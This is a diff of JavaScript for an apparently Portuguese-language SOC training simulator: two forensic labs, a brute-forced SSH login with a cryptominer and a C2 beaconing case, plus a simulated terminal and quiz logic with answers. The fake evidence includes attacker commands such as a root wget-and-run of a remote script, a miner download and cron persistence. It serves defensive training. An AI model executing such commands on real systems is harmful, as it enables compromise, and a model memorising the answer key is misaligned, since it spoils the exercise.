+2026-06-18 03:11:13 web-prod-01 sshd[2017]: Failed password for root from 203.0.113.66 port 51088 ssh2
+2026-06-18 03:11:18 web-prod-01 sshd[2019]: Failed password for deploy from 203.0.113.66 port 51102 ssh2
+2026-06-18 03:11:24 web-prod-01 sshd[2022]: Failed password for deploy from 203.0.113.66 port 51120 ssh2
+2026-06-18 03:11:31 web-prod-01 sshd[2025]: Accepted password for deploy from 203.0.113.66 port 51140 ssh2
+2026-06-18 03:11:31 web-prod-01 sshd[2025]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+2026-06-18 03:12:05 web-prod-01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/wget http://203.0.113.66/x.sh
+2026-06-18 03:12:40 web-prod-01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash x.sh`,
+      "/home/deploy/.bash_history":
+`ls -la
+wget http://203.0.113.66/x.sh
+chmod +x x.sh
+./x.sh
+curl -s http://203.0.113.66/miner -o /tmp/.x/kdevtmpfsi
+crontab -l`,
+      "/etc/passwd":
+`root:x:0:0:root:/root:/bin/bash
+deploy:x:1000:1000:Deploy User:/home/deploy:/bin/bash
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin`,
+      "/etc/crontab":
+`# m h dom mon dow user  command
+* * * * * root /tmp/.x/kdevtmpfsi >/dev/null 2>&1`
+    },
+    ps:[
+      {pid:880,user:"root",cmd:"/usr/sbin/sshd -D"},
+      {pid:1402,user:"www-data",cmd:"nginx: worker process"},
+      {pid:2025,user:"deploy",cmd:"sshd: deploy@pts/0"},
+      {pid:3120,user:"root",cmd:"/tmp/.x/kdevtmpfsi"}
+    ],
+    net:[
+      {proto:"tcp",local:"10.0.0.5:22",remote:"203.0.113.66:51140",state:"ESTABLISHED",pid:2025},
+      {proto:"tcp",local:"10.0.0.5:44210",remote:"203.0.113.66:4444",state:"ESTABLISHED",pid:3120},
+      {proto:"tcp",local:"10.0.0.5:80",remote:"0.0.0.0:*",state:"LISTEN",pid:1402}
+    ],
+    tasks:[
+      {q:"Qual é o endereço IP do atacante?",answer:["203.0.113.66"],hint:"Filtre as tentativas de login: grep Failed /var/log/auth.log",xp:30},
+      {q:"Qual conta de usuário teve o login aceito (foi comprometida)?",answer:["deploy"],hint:"Procure por 'Accepted' no auth.log: grep Accepted /var/log/auth.log",xp:30},
+      {q:"Qual arquivo malicioso foi baixado e executado como root?",answer:["x.sh"],hint:"Veja os comandos sudo no auth.log ou o /home/deploy/.bash_history",xp:30},
+      {q:"Qual é o nome do processo malicioso em execução? (use ps)",answer:["kdevtmpfsi","/tmp/.x/kdevtmpfsi"],hint:"Rode 'ps' e procure um binário rodando a partir de /tmp",xp:35},
+      {q:"Para qual porta o processo malicioso se conecta no IP do atacante? (use netstat)",answer:["4444"],hint:"Rode 'netstat' e veja a conexão ESTABLISHED do PID do minerador",xp:35}
+    ]
+  },
+  {
+    id:"lab-c2", name:"Sinal Oculto", host:"fin-jump-02", diff:"Intermediário",
+    tagline:"O EDR sinalizou tráfego repetitivo saindo de uma estação. Caçe o canal de comando e controle.",
+    briefing:"O EDR marcou um padrão de tráfego periódico (beaconing) originado em <b>10.0.0.27</b>, passando pelo proxy <b>fin-jump-02</b>. Suspeita-se de um implante se comunicando com um C2 e possível exfiltração. Use os logs do proxy e do DNS, além de <code>ps</code> e <code>netstat</code>, para identificar o canal malicioso.",
+    fs:{
+      "/var/log/squid/access.log":
+`1718940001.123 10.0.0.27 GET http://cdn-update.xyz/ping 200 142
+1718940061.220 10.0.0.27 GET http://cdn-update.xyz/ping 200 142
+1718940121.330 10.0.0.27 GET http://cdn-update.xyz/ping 200 142
+1718940181.440 10.0.0.27 GET http://cdn-update.xyz/ping 200 142
+1718940241.550 10.0.0.27 POST http://cdn-update.xyz/upload 200 5242880
+1718940242.010 10.0.0.27 GET http://cdn-update.xyz/ping 200 142
+1718940301.660 10.0.0.27 GET https://portal.empresa.com/relatorios 200 31044`,
+      "/var/log/dns.log":
+`12:00:01 query A cdn-update.xyz -> 198.51.100.23
+12:01:01 query A cdn-update.xyz -> 198.51.100.23
+12:02:01 query A cdn-update.xyz -> 198.51.100.23
+12:03:05 query A portal.empresa.com -> 10.0.0.10
+12:04:01 query A cdn-update.xyz -> 198.51.100.23`,
+      "/home/svc/agent_note.txt":
+`Lembrete: o "agente de atualização" (agent.py) precisa rodar a cada minuto.
+Caminho temporário: /tmp/agent.py`
+    },
+    ps:[
+      {pid:512,user:"root",cmd:"/usr/sbin/sshd -D"},
+      {pid:1331,user:"svc",cmd:"/usr/bin/python3 /opt/app/server.py"},
+      {pid:4410,user:"svc",cmd:"python3 /tmp/agent.py"}
+    ],
+    net:[
+      {proto:"tcp",local:"10.0.0.27:49888",remote:"198.51.100.23:443",state:"ESTABLISHED",pid:4410},
+      {proto:"tcp",local:"10.0.0.27:8080",remote:"0.0.0.0:*",state:"LISTEN",pid:1331}
+    ],
+    tasks:[
+      {q:"Qual é o domínio de Comando e Controle (C2) contatado repetidamente?",answer:["cdn-update.xyz"],hint:"Veja os acessos repetidos no proxy: grep GET /var/log/squid/access.log",xp:30},
+      {q:"Qual é o endereço IP do C2?",answer:["198.51.100.23"],hint:"O /var/log/dns.log resolve o domínio malicioso para um IP",xp:30},
+      {q:"Qual processo é responsável pela conexão maliciosa? (use ps)",answer:["/tmp/agent.py","agent.py","python3 /tmp/agent.py"],hint:"Rode 'ps' e procure um script rodando a partir de /tmp",xp:35},
+      {q:"Qual porta o C2 usa? (use netstat)",answer:["443"],hint:"netstat mostra a conexão ESTABLISHED do agente para o IP do C2",xp:30},
+      {q:"Qual método HTTP no log do proxy indica a exfiltração de dados (envio de um grande volume)?",answer:["POST"],hint:"No access.log, procure o método diferente de GET com tamanho de resposta muito maior",xp:35}
+    ]
+  }
+];
+
+let LAB=null;
+
+function escT(s){return (s+"").replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");}
+function labResolve(fs,arg){
+  if(fs[arg]!=null) return arg;
+  const m=Object.keys(fs).filter(p=>p===arg||p.split("/").pop()===arg||p.endsWith("/"+arg));
+  return m.length===1?m[0]:arg;
+}
+function labRun(lab,raw){
+  const line=raw.trim(); if(!line) return "";
+  const parts=line.split(/\s+/), cmd=parts[0].toLowerCase(), args=parts.slice(1), fs=lab.fs;
+  if(cmd==="help") return LAB_HELP;
+  if(cmd==="clear") return "__CLEAR__";
+  if(cmd==="whoami") return "analyst";
+  if(cmd==="ls"){ return Object.keys(fs).sort().join("\n"); }
+  if(cmd==="cat"){ if(!args[0]) return "uso: cat <arquivo>"; const f=labResolve(fs,args[0]); return fs[f]!=null?fs[f]:"cat: "+args[0]+": arquivo inexistente"; }
+  if(cmd==="grep"){ if(args.length<2) return "uso: grep <termo> <arquivo>"; const term=args[0].toLowerCase(), f=labResolve(fs,args[1]); if(fs[f]==null) return "grep: "+args[1]+": arquivo inexistente"; const hits=fs[f].split("\n").filter(l=>l.toLowerCase().includes(term)); return hits.length?hits.join("\n"):"(sem correspondências)"; }
+  if(cmd==="ps"){ return "  PID USER       COMMAND\n"+lab.ps.map(p=>`${String(p.pid).padStart(5)} ${p.user.padEnd(10)} ${p.cmd}`).join("\n"); }
+  if(cmd==="netstat"){ return "Proto Local            Remoto                 Estado       PID\n"+lab.net.map(n=>`${n.proto.padEnd(5)} ${n.local.padEnd(16)} ${n.remote.padEnd(22)} ${n.state.padEnd(12)} ${n.pid}`).join("\n"); }
+  return cmd+": comando não encontrado. Digite 'help'.";
+}
+function labNorm(s){return (s+"").trim().toLowerCase().replace(/^["']+|["']+$/g,"").replace(/\s+/g," ");}
+function labAnswerOk(task,val){ const acc=Array.isArray(task.answer)?task.answer:[task.answer]; const v=labNorm(val); return acc.some(a=>labNorm(a)===v); }
+
+function openLab(id){
+  const lab=LABS.find(l=>l.id===id);
+  LAB={lab, history:[], histIdx:0, solved:new Set(), done:false, briefingOpen:true};
+  STATE.ui.view="lab"; renderNav(); renderView();
+}
+
+function viewLab(v){
+  if(!LAB){ go('socsim'); return; }
+  const lab=LAB.lab, total=lab.tasks.length, solved=LAB.solved.size;
+  const allDone=solved===total;
+  setHeading(lab.name, `Laboratório · ${lab.diff}`);
+  v.innerHTML=`<div class="lab-top">
+      <button class="btn ghost" id="labExit">← Hub SOC</button>
+      <span class="lab-diff" style="color:${({Iniciante:'var(--green)',['Intermediário']:'var(--gold)',['Avançado']:'var(--rose)'})[lab.diff]||'var(--text-dim)'}">${lab.diff}</span>
+      <span class="lab-progress">Tarefas: <b style="color:var(--cyan)">${solved}</b>/${total}</span>
+    </div>
+    ${allDone?`<div class="glass soc-fb ok" style="margin-bottom:14px"><div class="soc-fb-h">✓ Laboratório concluído!</div><p>Você reconstruiu o incidente e respondeu todas as tarefas. Bom trabalho, analista.</p></div>`:''}
+    <div class="glass" style="padding:16px 18px;margin-bottom:14px">
+      <div class="eyebrow" style="margin-bottom:8px">📋 Briefing do incidente</div>
+      <p style="color:var(--text-dim);font-size:13.5px;line-height:1.6">${lab.briefing}</p>
+    </div>
+    <div class="lab-grid">
+      <div class="terminal">
+        <div class="term-bar"><span class="term-dot" style="background:#ff5f56"></span><span class="term-dot" style="background:#ffbd2e"></span><span class="term-dot" style="background:#27c93f"></span><span style="margin-left:8px">analyst@${lab.host}: ~</span></div>
+        <div class="term-out" id="termOut"></div>
+        <div class="term-in-row"><span class="t-prompt">analyst@${lab.host}:~$</span><input id="termIn" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="digite um comando (help)"></div>
+      </div>
+      <div id="labTasks"></div>
+    </div>`;
+  $('#labExit').onclick=()=>{ LAB=null; go('socsim'); };
+  // terminal inicial
+  const out=$('#termOut');
+  out.innerHTML=`<div class="t-out">Conectado a ${escT(lab.host)}. Acesso de leitura. Digite <b>help</b> para ver os comandos.\nDica: comece com <b>ls</b> para ver as evidências disponíveis.</div>`;
+  const inp=$('#termIn');
+  function exec(raw){
+    out.innerHTML+=`<div class="t-cmd"><span class="t-prompt">analyst@${escT(lab.host)}:~$</span> ${escT(raw)}</div>`;
+    const res=labRun(lab,raw);
+    if(res==="__CLEAR__") out.innerHTML="";
+    else if(res!=="") out.innerHTML+=`<div class="t-out">${escT(res)}</div>`;
+    out.scrollTop=out.scrollHeight;
+  }
+  inp.addEventListener('keydown',e=>{
+    if(e.key==='Enter'){ const val=inp.value; if(val.trim()){ LAB.history.push(val); LAB.histIdx=LAB.history.length; exec(val); } inp.value=''; }
+    else if(e.key==='ArrowUp'){ if(LAB.histIdx>0){ LAB.histIdx--; inp.value=LAB.history[LAB.histIdx]||''; e.preventDefault(); } }
+    else if(e.key==='ArrowDown'){ if(LAB.histIdx<LAB.history.length-1){ LAB.histIdx++; inp.value=LAB.history[LAB.histIdx]||''; } else { LAB.histIdx=LAB.history.length; inp.value=''; } }
+  });
+  $('.terminal',v).addEventListener('click',()=>inp.focus());
+  renderLabTasks();
+  if(!allDone) setTimeout(()=>inp.focus(),60);
+}
+
+function renderLabTasks(){
+  const lab=LAB.lab, wrap=$('#labTasks'); if(!wrap) return;
+  wrap.innerHTML=`<div class="eyebrow" style="margin-bottom:10px">🎯 Tarefas da investigação</div>`;
+  lab.tasks.forEach((task,i)=>{
+    const done=LAB.solved.has(i);
+    const card=el('div','lab-task'+(done?' done':''));
+    card.innerHTML = `<div class="lab-q"><span class="lab-qn">${i+1}</span><span>${task.q}</span></div>`+
+      (done
+        ? `<div class="lab-solved">✓ Resolvido</div>`
+        : `<div class="lab-ans"><input placeholder="resposta..." autocomplete="off" spellcheck="false"><button class="btn">Verificar</button></div>
+           <div class="lab-hint-row"><a class="lab-hint-toggle">💡 Dica</a><span class="lab-feedback"></span></div>
+           <div class="lab-hint" hidden>${task.hint}</div>`);
+    wrap.appendChild(card);
+    if(!done){
+      const input=$('input',card), fb=$('.lab-feedback',card);
+      const submit=()=>{
+        if(labAnswerOk(task,input.value)){ solveTask(i); }
+        else { fb.className='lab-feedback no'; fb.textContent='✕ incorreto — investigue mais'; input.classList.add('shake'); setTimeout(()=>input.classList.remove('shake'),400); }
+      };
+      $('button',card).onclick=submit;
+      input.addEventListener('keydown',e=>{ if(e.key==='Enter') submit(); });
+      $('.lab-hint-toggle',card).onclick=()=>{ const h=$('.lab-hint',card); h.hidden=!h.hidden; };
+    }
+  });
+}
+
+function solveTask(i){
+  if(LAB.solved.has(i)) return;
+  const lab=LAB.lab, task=lab.tasks[i], firstTime=!STATE.labsDone.has(lab.id);
+  LAB.solved.add(i);
+  if(firstTime){ floatXp(task.xp); addXp(task.xp); }
+  renderLabTasks();
+  if(LAB.solved.size===lab.tasks.length) finishLab();
+}
+
+function finishLab(){
+  if(LAB.done) return;
+  LAB.done=true;
+  const lab=LAB.lab, firstTime=!STATE.labsDone.has(lab.id);
+  STATE.labsDone.add(lab.id);
+  const bonus=firstTime?150:0;
+  setTimeout(()=>{
+    if(bonus){ floatXp(bonus); addXp(bonus); }
+    evalAchievements(); saveState();
+    toast('🧪','Laboratório concluído!', lab.name+(bonus?` · +${bonus} XP de bônus`:''));
+    renderView();
+  },300);
+}
+
+/* ---------- HUB DO SIMULADOR SOC ---------- */
+function viewSocSim(v){ viewSocHub(v); }
+function viewSocHub(v){
+  TRI=null;
+  setHeading("Simulador SOC","Laboratórios investigativos estilo hands-on e triagem de alertas.");
+  const diffColor={Iniciante:'var(--green)',['Intermediário']:'var(--gold)',['Avançado']:'var(--rose)'};
+  v.innerHTML=`
+    <div class="section-h"><h3>🧪 Laboratórios investigativos</h3></div>
+    <p style="color:var(--text-dim);font-size:13.5px;margin:-4px 0 14px;max-width:640px">Ambientes simulados com terminal de verdade. Investigue logs, processos e conexões para responder às tarefas — como num caso real de SOC.</p>
+    <div class="grid cols-2" id="labGrid"></div>
+    <div class="section-h" style="margin-top:18px"><h3>⚡ Triagem rápida</h3></div>
+    <div class="glass lab-card" id="triCard" style="display:flex;align-items:center;gap:14px;cursor:default">
+      <div class="level-ic" style="background:rgba(34,211,238,.14)">⚡</div>
+      <div style="flex:1;min-width:0">
+        <div style="font-family:var(--font-display);font-weight:700">Plantão de Triagem</div>
+        <div style="color:var(--text-dim);font-size:13px;margin-top:3px">${SOC_ALERTS.length} alertas para classificar e priorizar · melhor: <b style="color:var(--cyan)">${STATE.socBest||0}%</b></div>
+      </div>
+      <button class="btn" id="triStart" style="flex:none">Iniciar →</button>
+    </div>`;
+  const grid=$('#labGrid');
+  LABS.forEach(lab=>{
+    const done=STATE.labsDone&&STATE.labsDone.has(lab.id);
+    const card=el('div','glass lab-card lift');
+    card.innerHTML=`
+      <div style="display:flex;align-items:center;gap:10px;margin-bottom:8px">
+        <span class="lab-diff" style="color:${diffColor[lab.diff]||'var(--text-dim)'};border-color:${diffColor[lab.diff]||'var(--stroke)'}">${lab.diff}</span>
+        ${done?'<span class="lab-done-badge">✓ concluído</span>':''}
+      </div>
+      <div style="font-family:var(--font-display);font-weight:700;font-size:17px">${lab.name}</div>
+      <p style="color:var(--text-dim);font-size:13px;margin:6px 0 14px;line-height:1.5">${lab.tagline}</p>
+      <div style="display:flex;align-items:center;justify-content:space-between">
+        <span class="lab-progress">${lab.tasks.length} tarefas · terminal</span>
+        <button class="btn purple">Abrir laboratório →</button>
+      </div>`;
+    $('button',card).onclick=(e)=>{ e.stopPropagation(); openLab(lab.id); };
+    card.onclick=()=>openLab(lab.id);
+    grid.appendChild(card);
+  });
+  $('#triStart').onclick=startTriage;
 }
 
 
